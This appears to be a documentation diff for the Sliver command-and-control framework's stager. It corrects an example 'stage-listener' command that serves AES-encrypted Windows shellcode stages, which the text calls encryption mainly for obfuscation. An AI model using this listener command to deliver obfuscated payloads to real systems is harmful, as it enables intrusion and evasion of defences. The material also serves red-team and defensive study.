@@ -137,7 +137,7 @@ namespace SliverStager
 Sliver supports encryption and compression when serving stages. Compression options are `zlib`, `gzip`, and `deflate` (level 9). Encryption is done via AES-CBC-128, since this encryption is primarily for obfuscation we don't really need a more secure cipher mode.
 
 ```
-stage-listener --url http://192.168.0.52:80 --profile win-shellcode --aes-encrypt-key D(G+KbPeShVmYq3t6v9y$B&E)H@McQfT --aes-encrypt-iv 8y/B?E(G+KbPeShV
+stage-listener --url http://192.168.0.52:80 --profile win-shellcode --aes-encrypt-key D(G+KbPeShVmYq3t --aes-encrypt-iv 8y/B?E(G+KbPeShV
 ```
 
 If aes-encrypt-iv is not set it defaults to `0000000000000000`. After the stage generation is completed AES key and iv are displayed. Note that this example does not include compression:
